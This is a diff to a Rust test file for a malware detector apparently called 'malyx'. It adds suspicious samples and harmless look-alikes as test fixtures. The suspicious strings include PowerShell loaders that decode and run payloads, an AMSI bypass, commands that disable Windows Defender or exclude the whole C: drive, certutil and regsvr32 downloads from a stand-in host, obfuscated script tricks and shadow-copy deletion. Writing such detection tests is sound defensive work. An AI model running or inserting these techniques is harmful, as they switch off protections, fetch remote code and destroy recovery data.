@@ -203,6 +203,105 @@ fn suspicious() -> Vec<(&'static str, Vec<u8>)> {
                 .into(),
         ),
         (
+            "malyx_packed_powershell",
+            [
+                "$b = [Convert]::FromBase64",
+                "String($t)\n$s = New-Object IO.Compression.Gzip",
+                "Stream($m, $d)\niex $r.ReadToEnd()",
+            ]
+            .concat()
+            .into(),
+        ),
+        (
+            "malyx_packed_powershell",
+            utf16("$b = FromBase64String $t\n$c = $b | % { $_ -bxor 7 }\n[ScriptBlock]::Create($c)"),
+        ),
+        (
+            "malyx_script_loads_a_program",
+            [
+                "[System.Reflection.Assembly]::Lo",
+                "ad([Convert]::FromBase64",
+                "String($t))",
+            ]
+            .concat()
+            .into(),
+        ),
+        (
+            "malyx_script_loads_a_program",
+            [
+                "$p = $k::Virtual",
+                "Alloc(0, 9, 0x3000, 0x40)\n[Runtime.InteropServices.Marshal]::Copy($b, 0, $p, 9)\n",
+                "$k::Create",
+                "Thread(0, 0, $p, 0, 0, 0)",
+            ]
+            .concat()
+            .into(),
+        ),
+        (
+            "malyx_turns_off_protection",
+            ["GetField('amsiInit", "Failed', 'NonPublic,Static').SetValue($null, $true)"]
+                .concat()
+                .into(),
+        ),
+        (
+            "malyx_turns_off_protection",
+            ["Set-Mp", "Preference -DisableRealtime", "Monitoring $true"].concat().into(),
+        ),
+        (
+            "malyx_turns_off_protection",
+            ["powershell -c \"Add-Mp", "Preference -Force -Exclusion", "Path 'C:\\'\""]
+                .concat()
+                .into(),
+        ),
+        (
+            "malyx_turns_off_protection",
+            [
+                "[DllImport(\"kernel32\")] static extern bool Virtual",
+                "Protect();\nGetProcAddress($m, \"AmsiScan",
+                "Buffer\")",
+            ]
+            .concat()
+            .into(),
+        ),
+        (
+            "malyx_turns_off_protection",
+            ["sc stop WinDe", "fend & echo done"].concat().into(),
+        ),
+        (
+            "malyx_download_by_a_windows_tool",
+            ["certutil.exe -url", "cache -split -f \"https://a.test/a.txt\" a.txt"].concat().into(),
+        ),
+        (
+            "malyx_download_by_a_windows_tool",
+            ["ms", "hta vbscript:Close(1)"].concat().into(),
+        ),
+        (
+            "malyx_download_by_a_windows_tool",
+            ["regsvr32 /s /n /u /i:", "https://a.test/a.sct scrobj.dll"].concat().into(),
+        ),
+        (
+            "malyx_scrambled_script",
+            [
+                "var _0x1a2b=['a'];",
+                &"_0x1a2b[0x0]+".repeat(60),
+                "require(_0x1a2b[0x1]);",
+            ]
+            .concat()
+            .into(),
+        ),
+        (
+            "malyx_scrambled_script",
+            "Set s = CreateObject(Decode(\"V1NjcmlwdA\"))".into(),
+        ),
+        (
+            "malyx_scrambled_script",
+            ["set k=abcdef\r\n", &"%k:~2,1%%k:~-3,1%".repeat(30)].concat().into(),
+        ),
+        (
+            "malyx_scrambled_script",
+            "cmd /c p^ow^er^sh^ell -File a.ps1".into(),
+        ),
+        (
             "malyx_deletes_backups",
             "vssadmin.exe delete shadows /all & bcdedit /set {default} recoveryenabled No".into(),
         ),
@@ -343,6 +442,54 @@ fn harmless() -> Vec<(&'static str, Vec<u8>)> {
         (
             "PowerShell in a hidden window, with nothing else to hide",
             "powershell -WindowStyle Hidden -File backup.ps1".into(),
+        ),
+        (
+            "a script that reads a certificate and compressed data",
+            "$c = [Convert]::FromBase64String($text)\n\
+             $s = New-Object IO.Compression.GzipStream($m, $d)\nWrite-Output $s"
+                .into(),
+        ),
+        (
+            "a script that loads a library from the disk",
+            "[Reflection.Assembly]::LoadFrom(\"$PSScriptRoot\\a.dll\")\n\
+             [Reflection.Assembly]::LoadWithPartialName('System.Drawing')"
+                .into(),
+        ),
+        (
+            "a script that sets the antivirus",
+            "Set-MpPreference -DisableRealtimeMonitoring $false\n\
+             Add-MpPreference -ExclusionPath 'C:\\projects\\build'\nsc query windefend"
+                .into(),
+        ),
+        (
+            "a script that loads a part of Windows by its name",
+            [
+                "Add-Type -AssemblyName System.IO.Compression.FileSystem\n",
+                "[System.Reflection.Assembly]::Lo",
+                "ad('WindowsBase,Version=4.0.0.0')",
+            ]
+            .concat()
+            .into(),
+        ),
+        (
+            "a library that lists the functions of Windows",
+            ["!<arch>\n AmsiScan", "Buffer\0Virtual", "Protect\0VirtualProtectEx\0"]
+                .concat()
+                .into(),
+        ),
+        (
+            "tools of Windows that download nothing",
+            "certutil -hashfile a.iso SHA256\nregsvr32 /s a.dll\nmshta.exe C:\\a.hta\n\
+             rundll32.exe shell32.dll,Control_RunDLL"
+                .into(),
+        ),
+        (
+            "a scrambled web page, that can start nothing",
+            ["var _0x1a2b=['a'];", &"_0x1a2b[0x0]+".repeat(60), "document"].concat().into(),
+        ),
+        (
+            "objects whose name is a variable, and a few letters of a variable",
+            "Set s = CreateObject(name)\nSet t = CreateObject(str(dictionary))\nx = p^o^w\r\nset a=%b:~0,1%%b:~1,1%".into(),
         ),
         (
             "a script that starts a program",
